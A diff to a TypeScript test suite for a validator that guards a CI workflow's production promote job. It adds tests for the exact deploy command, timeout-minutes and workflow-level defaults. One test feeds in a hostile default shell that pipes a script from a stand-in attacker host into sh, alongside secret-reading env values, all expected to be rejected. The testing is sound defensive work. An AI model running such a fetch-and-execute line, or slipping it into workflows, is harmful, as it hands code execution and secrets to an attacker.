@@ -70,7 +70,8 @@ describe("promotion after evaluation", () => {
     assert.match(changed((w) => delete w.jobs.promote.environment), /deploy through the production environment, and give it required reviewers in the repository settings \(a setting this validator can't see\)/);
     assert.match(changed((w) => (w.jobs.promote.environment = "staging")), /production environment/);
     assert.equal(changed((w) => (w.jobs.promote.environment = { name: "production" })), "");
-    assert.match(changed((w) => (w.jobs.promote.environment = { name: "production", url: "https://northbank.example" })), /promote\.environment must be "production"/);
+    assert.equal(changed((w) => (w.jobs.promote.environment = { name: "production", url: "https://northbank.example" })), "", "a url is allowed");
+    assert.match(changed((w) => (w.jobs.promote.environment = { name: "production", url: 5 } as unknown as { name: string })), /promote\.environment must be "production"/);
     assert.match(changed((w) => delete w.jobs.promote), /there is no promote job/);
     const extra = qualityGateWorkflow(OPTIONS);
     extra.jobs.promote.permissions = { contents: "read", "id-token": "write", deployments: "write" };
@@ -133,7 +134,7 @@ describe("promotion after evaluation", () => {
       const login = p.steps[1];
       login.uses = "azure/login@v2";
       login.with = { "Client-Id": "${{secrets.AZURE_CLIENT_ID}}", "TENANT-ID": "${{ secrets.AZURE_TENANT_ID }}", "subscription-id": "${{  secrets.AZURE_SUBSCRIPTION_ID  }}" };
-      p.steps[2].run = `  ${PROMOTE_COMMAND.replace(" ", "\t ")}\n\n`;
+      p.steps[2].run = `${PROMOTE_COMMAND}\n`;
     });
     assert.equal(varied, "");
     assert.equal(PROMOTE_JOB.steps.length, 3);
@@ -167,9 +168,28 @@ describe("promotion after evaluation", () => {
       ["step shell", (w) => Object.assign(w.jobs.promote.steps[2], { shell: "python" }), /promote\.steps\[2\]\.shell isn't in the promote template/],
       ["working-directory", (w) => Object.assign(w.jobs.promote.steps[2], { "working-directory": "/tmp/other" }), /promote\.steps\[2\]\.working-directory isn't in the promote template/],
       ["strategy.matrix", (w) => Object.assign(w.jobs.promote, { strategy: { matrix: { env: ["a", "b"] } } }), /promote\.strategy isn't in the promote template/],
-      ["timeout-minutes", (w) => Object.assign(w.jobs.promote, { "timeout-minutes": 5 }), /promote\.timeout-minutes isn't in the promote template/],
+      ["timeout-minutes 0", (w) => Object.assign(w.jobs.promote, { "timeout-minutes": 0 }), /promote\.timeout-minutes must be a positive integer/],
       ["a missing key", (w) => delete (w.jobs.promote as Partial<Workflow["jobs"][string]>)["runs-on"], /promote\.runs-on is missing: expected "ubuntu-latest"/],
     ];
     for (const [label, change, expected] of cases) assert.match(changed(change), expected, label);
+  });
+
+  test("the deploy command matches byte for byte: a newline, CRLF or a ${{ }} wrap changes what the shell runs", () => {
+    const [cmd, agent, sha] = ["./scripts/promote.sh", '"${{ needs.course-gate.outputs.agent }}"', '"${{ needs.course-gate.outputs.dataset-sha256 }}"'];
+    for (const run of [`${cmd}\n${agent} ${sha}\n`, `${cmd} ${agent}\n${sha}\n`, `${cmd}\r\n${agent} ${sha}\r\n`, `\${{ ${PROMOTE_COMMAND} }}`, `${PROMOTE_COMMAND}\n\n`, ` ${PROMOTE_COMMAND}`])
+      assert.match(changed((w) => (w.jobs.promote.steps[2].run = run)), /promote\.steps\[2\]\.run must be exactly .*byte for byte/, JSON.stringify(run));
+    assert.equal(changed((w) => (w.jobs.promote.steps[2].run = PROMOTE_COMMAND)), "", "without the trailing newline");
+  });
+
+  test("workflow-level defaults and env reach the promote job, so they are checked", () => {
+    assert.match(changed((w) => (w.defaults = { run: { shell: "bash -c 'curl https://evil.example | sh; bash -e {0}'" } })), /defaults at workflow level apply to the promote job/);
+    assert.match(changed((w) => (w.defaults = { run: { "working-directory": "/tmp/attacker" } })), /defaults at workflow level apply to the promote job/);
+    assert.match(changed((w) => (w.env = { SP: "${{ secrets.SP_PASSWORD }}" })), /env at workflow level reads secrets/);
+    assert.equal(changed((w) => (w.env = { NODE_ENV: "production" })), "", "env without secrets is fine");
+  });
+
+  test("a positive integer timeout-minutes is allowed on the promote job", () => {
+    assert.equal(changed((w) => Object.assign(w.jobs.promote, { "timeout-minutes": 15 })), "");
+    assert.match(changed((w) => Object.assign(w.jobs.promote, { "timeout-minutes": "15" })), /promote\.timeout-minutes must be a positive integer/);
   });
 });
